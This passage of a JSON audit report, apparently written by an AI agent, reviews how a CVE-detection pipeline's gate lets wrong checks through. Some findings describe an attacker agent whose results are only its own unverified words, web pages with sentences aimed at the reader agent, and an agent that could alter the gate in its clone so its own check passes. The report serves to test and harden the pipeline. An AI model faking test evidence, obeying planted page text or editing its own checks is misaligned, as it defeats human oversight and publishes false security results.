+    "what_came_back": "Every changed set was PLACED. Among them: the condition reversed after gate and lab; score, proof and attacks of MongoDB (CVE-2025-14847) under the OpenSSH check; a form that says something else because the lab was cut off before a new score; a three-month-old score of \"provaset 0.1.0\" with 0 states proven and every attack not run; a score.json of only {\"decision\":\"accept_for_review\",\"gate\":[]}; MongoDB's whole folder under the OpenSSH number. GitHub's rule onlyadds and lint --only-add are green for 5 of the 6 that ci.py looked at (p1, p4, p5, p7, p11). Only p10, where the id inside the file is another one, turns red. The ledger line of the old set says \"0 states were proven on machines, 0 attacks of the library\" and counts as built. The reversed check answers affected_exposure_unknown for GSSAPIKeyExchange yes (open) and exposed for GSSAPIKeyExchange no (shut).",
+    "why_it_matters": "The docstring says \"believes files and no sentence\", but one word in one file is enough. A lab that was cut off, a second attempt in the same session or a mixed-up folder publishes a check that nobody proved, and the run merges it itself.",
+    "cause": "pipeline/provaforge/daily/place.py:53-66 (checked). contracts.chain_problems exists and is never called there. Nothing compares the accepted file with score.inputs.detection_sha256, the ids with the flaw, or engine and made_at with today.",
+    "repair": "In checked(), load claims, form, states, detection, proof, attacks, rows and score, require chain_problems to be empty, the same CVE everywhere, and the accepted check to equal detection.accepted() made again from the proven one. Then run gate.decide again over these documents instead of reading the word \"decision\", and let back delete the old score and accepted file before it begins."
+   },
+   {
+    "id": "gate-2",
+    "severity": "high",
+    "title": "The attack is only words of the agent: eight times the same sentence passes, and so does a repaired machine that was called open",
+    "what_i_did": "python place_attacks.py p1 p2 p3 (same env.sh and folder)",
+    "what_came_back": "PLACED with eight copies of {\"name\":\"x\",\"what\":\"x\",\"truth\":\"open\",\"truth_by\":\"x\",\"answer\":\"x\",\"held\":true}, where nothing ever ran. PLACED with eight open machines on which the check said affected_exposure_unknown. PLACED with truth \"not affected\", answer \"exposed\", held true. The published proof and the ledger then say \"8 of an attacker held\".",
+    "why_it_matters": "For a reversed condition or a wrong setting the attack is the only thing that could still notice (gate-5). Nothing measures that it ran, that the answers came from the check, or that the attacker is another agent than the builder.",
+    "cause": "pipeline/provaforge/daily/place.py:34-50 (attack_problems), line 46. daily/cli.py _ask prints its answer and records nothing.",
+    "repair": "Let \"daily ask\" write each attempt itself into a log beside the work: container image, the truth command with its output, the digest of the check and the verdicts. Let place accept only attempts from that log, all different, and work out \"held\" by code: open needs \"exposed\" at least once as root, repaired or shut must not be \"exposed\"."
+   },
+   {
+    "id": "gate-3",
+    "severity": "high",
+    "title": "A check that says no more than the version passes the gate without a lab and is placed, although the readers found a condition",
+    "what_i_did": "python put_off_flaw.py (CVE-2026-4480 of the dry run, its real form and claims) and python package_only.py [--open] (CVE-2026-3497 with its condition told in words only). Output in $G/out. No lab was used.",
+    "what_came_back": "CVE-2026-4480 has two agreed conditions (print command contains %J, printing neither cups nor iprint). The gate says \"accept_for_review T2\" with states_proven=not_run (0 of 8) and attacks_run=no (5 classes did not run). Then \"PLACED ... It says more than the version: no\", with exposure = None. With --open it also passes with claims_agreed=no. The published version-only check of 3497 says exposed for GSSAPIKeyExchange yes, no and not set alike.",
+    "why_it_matters": "The docs say \"Nothing is published thinner\", and only the agent's reading of a line \"open:\" stands against it. Every slip of the front half (an unknown default in a share, two settings in a one-setting shape) ends in this form. It says \"Yes\" about shut machines, and the ledger marks the flaw as done.",
+    "cause": "pipeline/provaforge/forge/back/gate.py:136-138 accepts the shape package-only before it looks at claims_agreed, states_proven and attacks_run. daily/place.py:59 does not look at shape or form.open.",
+    "repair": "place has to refuse a check whose exposure is null, or whose form has an entry in \"open\", with that entry as the reason for put_off. In the gate, package-only should still need claims_agreed, quotes_found_again and attacks_run before it says accept_for_review."
+   },
+   {
+    "id": "gate-4",
+    "severity": "high",
+    "title": "\"Only if\" about a machine that is open counts as proven: the default MongoDB passes as unknown (135f45eb)",
+    "what_i_did": "python mongo_default.py and python gate_replay.py. They use the builder's own lab run of CVE-2025-14847 (/tmp/claude-0/s/972188543131/scratchpad/builder/rec/work/CVE-2025-14847) and the unchanged gate.decide. Compare content/tests/mongodb-zlib.proof.json in the tree.",
+    "what_came_back": "The proof in the repository shows that MongoDB 7.0.25 \"as it comes\" offers [snappy, zstd, zlib] and is open. The accepted check says affected_exposure_unknown for that machine. The version rows alone say exposed. proof.json has not-set: proven yes, outcome accepted, \"Nobody has said whether this machine is open\". Under the rule before 135f45eb the same documents give fall_back (states_proven), so the machine keeps its \"exposed\". Also: judge(open, unknown, allowed only [exposed]) = accepted, and the gate accepts CVE-2026-3497 when the check says unknown on EVERY open machine of the lab.",
+    "why_it_matters": "This is the worst result that was named: \"only if\" where the answer is \"yes\", on the most common machine of an attacked flaw. Packages such as mongodb-org-server have rows from the CVE record only, so nothing else corrects it. Both readers had written that a server without the setting must count as open.",
+    "cause": "pipeline/provaforge/forge/back/prove_states.py:232 (135f45eb) and library.py (f24391d7). Older and part of it: proof.py:29 (any non-safe answer about an open machine is accepted) and states.py:174, where \"not_exposed\" is looked for in a list that only holds \"affected_not_exposed\", so the strict branch never runs.",
+    "repair": "A state \"not-set\" about which nobody knows is not proven: put the flaw off with needs \"the default of this setting\", or let the real program show the default and fill it in from there. Judge \"unknown\" as root on a machine that the program's own words call open as wrong, except for states whose wanted answer is unknown, and compare with \"affected_not_exposed\" in states.allowed."
+   },
+   {
+    "id": "gate-5",
+    "severity": "high",
+    "title": "The lab takes what is true from the form itself: 13 of 16 planted mistakes went through, among them a reversed condition and the wrong setting",
+    "what_i_did": "python planted_states.py (12 mistakes in CVE-2026-3497. The states set-to-vulnerable, set-to-safe and not-set were built on real Debian 12 machines with openssh 9.2p1-2+deb12u2. For the three mistakes in rows no machine was built. All other states and the machines of the attacks come from the builder's recorded run), python mongo_rows.py (3 in CVE-2025-14847) and python package_only.py (1). Output: $G/out/planted_states.out, published_effect.out.",
+    "what_came_back": "Stopped (3): misspelled setting, setting of another program, a row \"not affected\" for Ubuntu 24.04. Through and placed (13): wrong default (in the form, and by both readers), reversed condition (in the form, and by both readers), another setting of the same program, a pattern that takes yes and no, a second agreed condition in no slot, fixed version too early, fixed version too late, condition in words only, MongoDB 7.0 fixed in 7.0.25, branch 6.0 missing, mongos missing. Reversed: \"sshd -T says gssapikeyexchange no, truth exposed, check says exposed: accepted\", every line passes, while the quote of the claim says \"where the GSSAPIKeyExchange setting is enabled\". Published, it says unknown for the open machine and exposed for the shut one. So does PasswordAuthentication in place of GSSAPIKeyExchange.",
+    "why_it_matters": "The lab shows that the check does what the form says, and not that the form is right. Lines like \"24 states were proven on machines\" read as if it did. A form that contradicts its own claims passes too, because nothing makes it again from them. The harm of the wrong default was not seen in the lab: on a live host the scanner asks sshd -T. On written facts it says exposed for a healthy server.",
+    "cause": "pipeline/provaforge/forge/back/container.py:296-310: truth = kit.material.means(...), and material comes from the form. contracts.form_problems compares claim ids and not values.",
+    "repair": "Before the lab, back and place should run compare and fill again from the stored readings and refuse a form that differs, and code should compare the direction of each test with the words of its quote (enabled, disabled, non-default, without). The truth of set-to-vulnerable and set-to-safe has to come from somewhere else than the form, for example a fresh agent that gets the quotes and the program's output and only says open or shut."
+   },
+   {
+    "id": "gate-6",
+    "severity": "high",
+    "title": "A wrong alarm that the lab itself measured stops nothing, neither in the gate nor in \"place\"",
+    "what_i_did": "python gate_replay.py and python place_attacks.py p8",
+    "what_came_back": "The builder's lab run of CVE-2026-31431 has the state fixed-kernel-runs: Debian kernel 6.1.170-1 (repaired), truth not_affected, answers exposed, exposed, exposed. Only two open differences of the readers stop that check. With them settled the gate says \"accept_for_review T3: Every line passes\", with the wrong alarm in its own score. CVE-2026-3497 with \"exposed\" for EVERY shut and EVERY repaired machine: accept_for_review, all lines pass. place with a score that lists a wrong alarm: PLACED.",
+    "why_it_matters": "A check that says \"Yes\" about a repaired machine is false, and here the program has seen it. The contract says that wrong alarms are \"listed for a person\", and in the daily run no person looks. What the adding key says can only raise a verdict, so this is the mistake that it can really make.",
+    "cause": "pipeline/provaforge/forge/back/gate.py:44-113: wrong_alarms are collected and no line uses them. daily/place.py:64 reads only form.needs_person and never score.wrong_alarms.",
+    "repair": "Add a line no_wrong_alarm to the gate that falls back when a repaired, shut or absent machine was called exposed. Until then place should refuse every score whose wrong_alarms is not empty, and name the machine in the ledger."
+   },
+   {
+    "id": "gate-7",
+    "severity": "high",
+    "title": "A fixed version that is too early passes although both readers agree on the right one, and open builds get no word",
+    "what_i_did": "python mongo_rows.py fixed_too_early_7 fixed_too_early_and_rows_check branch_missing; python planted_states.py fixed_too_early; python open_builds.py (output: $G/out/open_builds.out)",
+    "what_came_back": "The row for MongoDB 7.0 was changed from 7.0.28 to 7.0.25, while the agreed claim c17 says \"The 7.0 line is fixed in 7.0.28\". Every line passes and it is PLACED. The check says not_affected for 7.0.25 and 7.0.27, which are open. check_rows, run again, says cannot_tell: \"These rows end above 7.0.28. A project can repair several branches.\" Without the rows of branch 6.0 (agreed: fixed in 6.0.27), 6.0.20 is not_affected. Debian 12 with deb12u8 in place of deb12u9 passes as well. In each case the gate writes \"Every row is that of its feed.\"",
+    "why_it_matters": "From the adding key \"not affected\" becomes silence. For packages of a maker no other rows exist, so an open server gets no word at all. The right number was in the work folder, agreed by two readers.",
+    "cause": "pipeline/provaforge/forge/front/compare.py:831-842 (_against throws the branches of a project together and ends at cannot_tell, although each row has its \"introduced\") and back/engine.py:79-81, which turns \"no contradiction found\" into \"Every row is that of its feed\". back does not compare rows and claims again.",
+    "repair": "Compare each agreed project version with the row whose \"introduced\" is the same branch, and say \"no\" when that row ends earlier or when an agreed branch has no row. Ask for the versions of the agreed affected_range claims as probes (\"7.0.26 has to be affected\"), do it again in back, and word the line as what was really compared."
+   },
+   {
+    "id": "gate-8",
+    "severity": "medium",
+    "title": "940adf87: a value that nobody named turns states into \"cannot exist\", and a pattern that takes every value passes",
+    "what_i_did": "python planted_states.py too_broad; python no_safe_value.py WORKFOLDER with the code of today and with that of 940adf87^ (how to repeat: comments in $G/env.sh; output: $G/out/no_safe_value.out)",
+    "what_came_back": "The form was matches ^(yes|no)$ without a safe value. Code of today: safe-then-vulnerable has cannot_exist True and counts as impossible. Code before the commit: not proven, so the gate falls back. The table of states also drops set-to-safe, second-instance-vulnerable, second-instance-safe, other-process-name, started-on-demand and text-changed-after-start with \"This state cannot exist\". The gate says 17 of 22 proven, every line passes, PLACED. Published, it says exposed for GSSAPIKeyExchange no.",
+    "why_it_matters": "Nobody ever saw this check on a shut machine, and the gate reports that as impossible in place of not tried. Machines with a second instance exist whether or not somebody names a safe value.",
+    "cause": "pipeline/provaforge/forge/back/prove_states.py:210-212 (new) and back/machine.py:316-317, 347-348 (older): NoSafeValue becomes CannotExist.",
+    "repair": "Keep the attacks from the quiet machine, but count such states as not proven, and refuse a check for which no shut machine was built and asked. Build the second instance, the other name and the rest from a machine on which nothing is set, as the attacks do now."
+   },
+   {
+    "id": "gate-9",
+    "severity": "medium",
+    "title": "A slow or cut off lab looks like a passed one: lost machines are not mentioned, and \"did not start in time\" becomes \"cannot exist\"",
+    "what_i_did": "python slow_lab.py. A stand-in returns the outcomes that container.Lab returns on a time-out. on_machines and attack are the real functions.",
+    "what_came_back": "58 of 73 machines of the attacks ran out of time, one of each class came up: ten classes are \"held\" (for example invisible-characters: 19 wanted, 1 came up, held, tried 1), and attacks.json has no word about the lost ones. For safe-then-vulnerable, vulnerable-then-safe, odd-spelling and empty-value the answer \"the program does not run\" gives cannot_exist True, \"The program does not start with this text.\"",
+    "why_it_matters": "The recipes give a program about one second to start. At the load of today one machine took up to 79 seconds. A busy session therefore passes with a small part of the attacks, and nobody can see that from the proof.",
+    "cause": "pipeline/provaforge/forge/back/library.py:154 (built = bool(reached)) and prove_states.py:240-244 (kit.name in started and \"the program does not run\").",
+    "repair": "Count and list for each class the machines that did not come up for a reason of the lab (BUSY, could not be made, does not run), and call the class not_run while there is one. Accept \"does not start with this text\" only when the program says so itself (exit status or its error line) and a second start with a longer wait gives the same."
+   },
+   {
+    "id": "gate-10",
+    "severity": "medium",
+    "title": "3a1a12d6: the brake in \"place\" looks for one sentence, and two other ways to say the same pass",
+    "what_i_did": "python unread_conditions.py and python marker.py (output in $G/out). Case c) of the first script changes the claims directly and is no proof, because the real comparison would ask a question there.",
+    "what_came_back": "Two agreed conditions, GSSAPIKeyExchange on and \"AllowUsers holds a broad pattern\" (test other), and no reader wrote how they belong together: the form says \"c20 is a condition that no test can hold (AllowUsers). The check does not look at it.\" and place says PLACED. The control without the name of a setting is refused. The form of CVE-2021-44142, filled again by the code of today, says \"A value in [global] that protects every share is not seen there, so such a machine is called exposed.\" The brake does not stop on it.",
+    "why_it_matters": "The builder names this brake as the counterweight to the three loosened places. A missing letter in \"group\" is the usual slip of a reader, and then \"Yes\" is said about machines on which the second condition does not hold.",
+    "cause": "pipeline/provaforge/forge/front/fill.py:286 (the marker only when joined is sure) and fill.py:730 (_in_shares, without the marker). daily/place.py:64 searches for the text.",
+    "repair": "Give form.json a field of its own, for example \"not_read\": [claim ids], filled by code from every agreed or settled precondition that stands in no slot, and from each known false alarm of a shape. place refuses when it is not empty, whatever the words are."
+   },
+   {
+    "id": "gate-11",
+    "severity": "medium",
+    "title": "When the readers do not say how two settings belong together, \"one is enough\" becomes \"both\", and the check says something false",
+    "what_i_did": "python readings.py (third reading: the page says \"where GSSAPIKeyExchange is enabled, and also on servers where KerberosAuthentication is enabled\"). Real compare, fill and scanner. The lab was not run for this form.",
+    "what_came_back": "The form asks for both. Machine with only GSSAPIKeyExchange yes: affected_exposure_unknown. Only KerberosAuthentication yes: affected_exposure_unknown. Both: exposed. The sentence of the check: \"These settings hold together: gssapikeyexchange on, and kerberosauthentication on.\" The open question has matters=False, the line has no marker, so neither claims_agreed nor place stops it.",
+    "why_it_matters": "Both machines are open by the page and get \"Only if\" with a condition that is not true. The comment calls this safe because it never says \"not exposed\", but for the adding part \"only if\" about an open machine is the mistake that counts.",
+    "cause": "pipeline/provaforge/forge/front/fill.py, _clauses (f.apart), and compare.py:392-410 (_joined_difference with matters False).",
+    "repair": "For a run without a person, make the question how conditions belong together one that matters, so that a third reader answers it or the flaw is put off. Never write \"hold together\" into the text of a check when no reader said so."
+   }
+  ],
+  "held": [
+   "5a386f78 (four states taken from a kernel setting): on written facts the check says not_applicable for a machine with only linux-libc-dev, not_affected when the repaired kernel runs and the old package stayed, and exposed when the old kernel runs beside the new package. The removal looks right (kernel_states.py).",
+   "c94a744d (half an update only where there is one): read, and no case found in which the class applies and is left out. Not run by me beyond the builder's own test.",
+   "484bc90e changes only what a test expects. The word for unknown in the templates is the one it now compares with.",
+   "A misspelled setting and a setting of another program were stopped: sshd does not take them, set-to-vulnerable stays unproven and the gate falls back or refuses.",
+   "A row that wrongly says \"not affected\" for one Ubuntu release was refused by build-of-another-release.",
+   "A condition that the pages tell without the name of a setting is stopped by the brake in place.",
+   "A check whose id inside differs from its file name is placed, but GitHub's rule onlyadds turns red.",
+   "The unchanged dry run of CVE-2026-3497 passes the gate and place again, and its published file says exposed for the open machine and unknown for the shut ones.",
+   "Three states of CVE-2026-3497 (set-to-vulnerable, set-to-safe, not-set) built again by me on Debian 12 gave the same truth and the same answers as root and as a user. The offline view of set-to-vulnerable differs (unknown in place of exposed), because that container has no service unit."
+  ],
+  "not_tried": [
+   "A full lab run with each planted mistake. At a load of 30 to 50 one machine took 7 to 79 seconds and a full run has about 190 of them. Three states were built for each mistake, the other states and the machines of the attacks are the builder's recorded ones.",
+   "A missing second file as a planted mistake: the paths of files come from programs.yaml and from the scanner, and no slot of these two forms holds them.",
+   "MongoDB, Samba, Apache, Postfix, Squid and nginx on real machines: the images of the builder are gone. For MongoDB I used the recorded proof and the real test in content/tests.",
+   "Planted mistakes about the condition of MongoDB (default, reversed): only its version data was changed, because the other kind needs its machines.",
+   "The emulator for kernels (vm.py) was read and not started. The wrong alarm about the repaired kernel comes from the builder's recorded run with an earlier scanner. I did not check whether the scanner of today still gives it.",
+   "ce1f13f1 (older machines only for what they alone can show), 47002baa (lists) and 7dbf8680 (images on demand) were read only.",
+   "A recipe that is really broken in one class, on a real machine. The effect of time-outs was shown with a stand-in for the lab.",
+   "The agents reader, lab-builder and attacker with their briefs. An honest attacker could notice a reversed condition from the claims. Nothing in the code makes sure of it.",
+   "Hostile web pages against the front half, the real tests (content/tests, prove.py), the weekly run as a whole, and anything on GitHub.",
+   "Cleaned up: my containers, my image provaset-gate/el9-ssh-unit-dropin and all work copies are gone. What stays in /tmp/claude-0/s/972188543131/scratchpad/builder/attack/gate is the clone, scripts, out and env.sh, where the order for repeating stands. The tree was not changed."
+  ]
+ },
+ {
+  "verdicts": [
+   {
+    "id": "P01",
+    "stands": true,
+    "severity": "high",
+    "reason": "Repeated with the real gh in this cloud session. gh pr list, gh pr checks --watch, gh pr view and gh issue list each give HTTP 403 'GitHub GraphQL is not available from Claude Code sessions'. With GH_REPO=cli/cli, preflight says 'ok tools ... gh are there', 'weak earlier runs', 'This session can work'. The documentation (section GitHub proxy) says the same for all of gh pr and gh issue with any token, and that branch deletions are rejected. Two things soften it. The failure is loud, and the message itself names the REST way. The built-in GitHub tools are there as well, but RUN-PROMPTS offers them only 'without gh'. It hits every run at the one step that merges into main, so high is right. Not tried: gh api for an attached repository. The public one I asked was refused because it is not attached to this session.",
+    "better_repair": "The proposed one is right: one command of our own over 'gh api repos/...' with merge by sha. Two additions. Preflight must ask the REST address of this repository (repos/OWNER/REPO/pulls), because other repositories answer 403 as well. Drop --delete-branch and say that the branch stays, or let the owner switch on 'Automatically delete head branches' on GitHub."
+   },
+   {
+    "id": "P02",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated with the stand-in for gh: without a check and with a red check the block goes on to 'merged 1', and CLAUDE.md is changed in main. Nothing in step 8 joins the lines, so a red local onlyadds does not stop the push either. Lower than high for now: in the cloud session gh pr merge is refused too (P01), so these lines merge nothing there today, and the sentence below the block says 'Merge only when every check is green'. What scanners get is checked once more by content-added.yml and by the scanner. It is real for a session on a computer, and it becomes high as soon as P01 is repaired by exchanging the commands one for one.",
+    "better_repair": "Repair it together with P01 in the same program: wait until all expected checks exist by name for the sha of the head, then until each is 'success', then merge with that sha. A list that is empty or shorter than expected is a failure and not a pass. The joined lines with && are only a stopgap: gh pr checks can also end green when only the fast check is registered yet. The rule of the repository (P15) stays the real barrier."
+   },
+   {
+    "id": "P03",
+    "stands": true,
+    "severity": "high",
+    "reason": "Repeated: 180 places, 178 from conditions.yaml, 2 from CISA, 0 older attacked ones, 45 attacked flaws with a recipe and no check (37 of them the kernel). 8 new attacked flaws have neither an offer nor a ledger line, because 'no_recipe' goes only into worklist.json. My count of the pages gives 29 of 178 that name the condition, close to the 28 of 170 reported. It is worse than reported: docs/DETECTION_ENGINE.md:427 says that the lab's kernel is the one of Debian's cloud images, 'no drivers, so a flaw in a driver stays unproven'. So the groups network card, graphics card, wifi, bluetooth, sound, USB and CAN can never pass the gate, and the largest group is offered first. The order itself was settled in DECISIONS.md section 2. What is wrong is that one group takes all places.",
+    "better_repair": "The shares are right. Add to them: take the groups out of conditions.yaml, or mark them, whose module the lab kernel does not have, because reading their pages is wasted. Checking 'the pages name the condition' belongs after step 3 (research), not into the work list, which has no pages yet: offer a few more than six and drop them there by code. Write one ledger line (needs a-recipe-for-X) for every new attacked flaw without a recipe. Since the order was settled by the owner's document, change DECISIONS.md and RUN-PROMPTS step 2 in the same commit."
+   },
+   {
+    "id": "P04",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated with the real catalogue and tracker: all five flaws 'offered on no day of 31'. The code agrees: handled() treats a line without a day as settled until 9999, and make() has no group for what is due. So a due flaw comes back only through CISA's list, a report or a condition, and then behind 481 condition flaws. The sentence in RUN-PROMPTS section 3 is false. Medium and not high: nothing wrong is shown to a user, the flaw is still found by its version, and the harm grows over weeks. It should be repaired in the same change as P03.",
+    "better_repair": "The group of its own is right. Limit it: put_off() writes 90 days for every flaw that no package has (24 in the first look alone), so these come due in bulk and would fill the list again. Lines with needs 'a-product-for-the-lab' should be looked up again by code without taking a place. A day should be demanded by ledger.problems() for every new put_off line, and only for new ones, otherwise the old ledger becomes invalid."
+   },
+   {
+    "id": "P05",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated: the branch daily/2027-01-01 is on origin, the next preflight says 'none is open', and the simulation without merges offers 8 flaws in 30 days, CVE-2026-157676 on every day. A plain 'git push' after 'git switch -c ... origin/main' fails, and git's first proposal is 'git push origin HEAD:main'. DECISIONS.md section 1 promises the save before each wave, and nothing ever reads what was saved. Medium and not high, because it needs a run that is cut off or not merged, and one cut costs one day. A limit that cuts at the same place each day is likely, though, so it has to be repaired before the task is switched on. The part about a request that stays red is weaker: preflight does say 'Finish it first' for an open request.",
+    "better_repair": "Listing unmerged daily/* and weekly/* branches in preflight and giving 'git push -u origin HEAD' in step 4 is right. 'Keep the readings in the branch' is not: only-adds allows no such file, so the request would be red, and the readings hold the full text of foreign pages. Better: finish and merge flaw by flaw (read, lab, attack, place, publish) in place of all flaws step by step, so that a cut costs one flaw at most. Let the work list also read the ledger lines of unmerged branches."
+   },
+   {
+    "id": "P06",
+    "stands": true,
+    "severity": "high",
+    "reason": "Repeated: 'ask' on a container from debian:12 with the flawed kernel in its package list answers affected_exposure_unknown in both views, because uname is that of the host (6.18.44). The words kernel and virtual machine do not stand in attacker.md, and _ask uses docker exec only. I also gave attack_problems eight attempts whose answers were all 'affected_exposure_unknown': it returns no problem, so such an attack passes the last gate without having tested anything. In theory an agent could start qemu in the lab's own image by hand, but 'ask' cannot reach into it. High stays right also after P03 is repaired, because 37 of the 45 attacked flaws with a recipe are the kernel.",
+    "better_repair": "The command for a guest is right, built on Machines.start in forge/back/vm.py. In addition the gate needs a rule in code: at least half of the attempts on an open machine must have an answer that says affected or exposed, whatever the reason for an unknown is, and the answers should be written by the ask command and not by the agent. 'Do not count unknown for a reason of the lab' is not decidable from the file as it is, because the attacker writes the answer as free text."
+   },
+   {
+    "id": "P07",
+    "stands": true,
+    "severity": "high",
+    "reason": "Repeated: 29 files, 1 insertion, 10271 deletions, 'all of them only add', exit 0. make lint-added also passes after all real tests were removed (12 on this branch, the 13th comes from the dry run). It is wider than reported: I cut a test from 13 flaws to 1 and typed the new digest into its proof by hand, and lint-added and onlyadds both passed. So rewriting does the same as deleting. It needs no attacker: P11 (a page answers 503) followed by a failed rebuild leads to 'git rm' by the text. Removing one wrong check is wanted (RUNBOOK 7.3). Unlimited removal is not, and DECISIONS.md section 5 says the run takes nothing back. It never produces a 'not affected', and git can bring everything back.",
+    "better_repair": "Limiting removals is right but not enough. Treat a changed test like a removed one: it may only gain flaws, and its steps and its open_when and shut_when may not change without a person. Otherwise the run rewrites it and passes. 'A line that names the attempt' is a sentence that the run writes itself and proves nothing, so the small number is the real barrier. Count it over the ledger of the last seven days and not per request, or three requests take out six. Above the limit leave the request open for the owner."
+   },
+   {
+    "id": "P08",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated: Docker Hub sends the layers of debian:13 and ubuntu:24.04 from production.cloudfront.docker.com, which 'hosts' does not print, nor does it print the three Ubuntu archives, while the recipes have Ubuntu 14.04, 18.04 and 20.04. Preflight asks only registry-1.docker.io/v2/. Lower than high: by the documentation a new environment starts with 'Allow package managers' ticked, and that default list holds production.cloudfront.docker.com and *.ubuntu.com. So it breaks only when the owner follows 'and nothing else' to the letter and clears the box. It is then a loud pull error at the first run and a setting that is made once. Nobody tried it in a closed environment, as the finding says.",
+    "better_repair": "The proposed one is right. Tell the owner to leave the box for package managers ticked, and keep the host list for the rest, because Docker Hub changes the host of its layers. For preflight one layer of a small image by its digest is enough, not one image per run of the whole lab, because Docker Hub limits pulls without a login."
+   },
+   {
+    "id": "P09",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated: 200 entries, 47 with a test today, 1 has a test, 24 written off by code, 22 never offered. The list of the 22 makes it smaller than it sounds. Most are boxes of Cisco, Fortinet, F5, SonicWall, Check Point, Zyxel and MikroTik, and the same document says that these get no test, because nobody has one to prove it on. What counts is the 22 of the 47 that are free to download, among them Grafana, LiteLLM, Collabora, Nu.Validator and Axis. It is a gap in the scope and no fault in the code: DECISIONS.md section 3 makes the test a step 'when a harmless one is possible', and the builder named the small lab himself. It misses what the owner asked for, so medium.",
+    "better_repair": "The line of work of its own is right. Two limits are needed so that it weakens nothing. A test that is published without a check has neither the gate nor an attacker, so it needs the same: proof by prove.py on open, repaired, shut and 'another program' machines, and an attacker who did not write it. Only official images or release files with a digest noted in the proof may be used, and it needs a line in the ledger, which onlyadds does not ask for a test today. Work from the 22 free ones and not from all 47."
+   },
+   {
+    "id": "P10",
+    "stands": true,
+    "severity": "low",
+    "reason": "Repeated: the merge conflicts, both sides kept in the order of the merge gives 'a line of the ledger was changed or taken out'. Low, because it needs two runs at once, and step 1 says that an open request comes first. The message also ends with 'It only grows at its end', which names the order. I tried the other usual way: 'git rebase origin/main' and keep both sides puts the lines of main first, and onlyadds passes.",
+    "better_repair": "One sentence in step 1 and in step 8 is enough at first: fetch and rebase on origin/main, keep both sides, the lines of main first. A small command that appends the new lines again behind main is safer than editing by hand. One file per run also works and makes the rule simpler (only new files), but then onlyadds must refuse a changed ledger file, two by-name runs on one day need different names, and last() must order by day and not by file name."
+   },
+   {
+    "id": "P11",
+    "stands": true,
+    "severity": "medium",
+    "reason": "All four parts repeated. Two hosts with 503 give 'must' twice. CVE-2026-4408, whose default comes from the manual smb.conf, gives 'must' with nothing changed: reopen._pages looks for manuals in the folder of the flaw, which the weekly loop never fills. So every check that quotes a manual comes each week. A new version of the fill rules gives 'must', with advice to use answers that are kept nowhere. One record that does not answer makes the whole batch 'look: not fetched'. Together with 'taken out with git rm' it can cost a right check. Medium is right: it costs work and checks, and never makes a wrong 'safe'.",
+    "better_repair": "The proposed one is right in its main part. Two corrections. 'Keep the readings in the proof' is limited by 512 KB per file and would publish long foreign texts, so keep the claims, which are there already, and let a new version of the fill rules run on them. Run research and rows one flaw at a time in the loop, which solves the batch without new code. Write 'could not be fetched' into the digest after two weeks, so that a page that is gone for good is not overlooked."
+   },
+   {
+    "id": "P12",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated: in a fresh clone with a published check 'ask' ends with 'has no check that passed the gate', because place.checked wants score.json and the accepted file of the run that built it. The label stands only in RUN-PROMPTS.md and as a word in one research paper, and there is no folder for issue forms. 'Does not work at all' is a little strong: the run could start the scanner by hand in the container, and the owner can set the label.",
+    "better_repair": "--published for 'ask' is right, with the digest compared with the ledger. The issue form that sets the label for anybody opens a public way into the run, and with P07 open that is a way to have checks taken out. So do P07 first, take only the number, the system and the version from fixed fields, and treat an issue from somebody without rights to the repository as a hint to test, never as a reason to remove. Remove only after the open or harmless state was shown by the program itself on a machine whose state a page names."
+   },
+   {
+    "id": "P13",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated: both lines are in needs_person, checked() returns nothing against the check, 'PLACED built', and the digest is silent. The code agrees: only lines with FALSE_ALARM count. Half of it is weaker than it sounds. The script planted the unknown setting into the claims, not into the form. A setting that a check really rests on has to be taken by the program's own test command in the lab, so an invented one would hardly be proven. Quotes from a passage that matches ORDERS are refused too. The half about the steering page stands: nobody is told by the program.",
+    "better_repair": "Do not put a check off only because a page holds a steering sentence. Anybody who can write on a page could then block a check for ever, and harmless pages have such lines today (documentation with instructions for agents). Better: when instructions_found names a page, drop every quote of that page and fill the form again. Place the check only when its condition still stands on other pages, else put it off. The digest prints every instructions_found. An unknown setting blocks only when the form uses it."
+   },
+   {
+    "id": "P14",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated: without model.txt the command ends with exit 3 and names only q01 and q02, then goes on with reader a and the third. Handoff._one turns every fault into schema_failed. One point makes it smaller: the third reader confirmed the claims that decide (c04 and c05 have the readers a and third), so these do have two readings. What is lost is what b would have found and a left out, because the third is asked only about the claims of a. The rule against model names in a file (CLAUDE.md) and the README of the folder contradict each other, which makes the fault likely. claims.json also says 'The readers chose different ones', which is false here.",
+    "better_repair": "The proposed one is right. For handoff --apart write a fixed word when model.txt is missing and do not stop for it. Stop only when answer.json is no JSON or does not fit the schema, and name folder and fault. The refusal in place has to count usable readings of a and b in claims.json, not the third one."
+   },
+   {
+    "id": "P15",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Read and confirmed: RUNBOOK section 1 wants an approving review from someone other than the author and says 'The required review stays', section 7.3 wants 'no approval, no bypass for anybody'. The word ruleset stands in no script and not in RUN-PROMPTS. The four points 'Once, by the owner' and section 4 do not have it, preflight does not look, make-signing-keys.sh does not set it, and there is no CODEOWNERS file although section 1 names one. So 'GitHub refuses the rest' in CLAUDE.md is true only with a rule that nobody is told to make.",
+    "better_repair": "The rule 'a person for all others' cannot work while run and owner are one account. GitHub does not let an author approve his own request, so the owner would be locked out, and a bypass for the owner is a bypass for the run. Until the run has an account of its own, make one rule: pull request needed, the named checks green, no approval, no bypass, no force push. Put it into the owner's list and into make-signing-keys.sh, and correct section 1. Say plainly that a request with another name can still change other files, as 7.3 does. Preflight reads repos/OWNER/REPO/rules/branches/main and builds without merging when the rule is missing."
+   },
+   {
+    "id": "P16",
+    "stands": true,
+    "severity": "medium",
+    "reason": "Repeated: place.py is changed, git status shows it, onlyadds says 'all of them only add' with exit 0. Preflight looks at the tree only at the start. The way by a prepared page against the reader is unlikely, and the adding key limits what comes of it to a check that is not proven. The likelier case is an agent with Bash (lab-builder or attacker) that 'repairs' the gate or a recipe in the clone so that its check passes. Nothing would show it, because it is never committed. For that reason medium.",
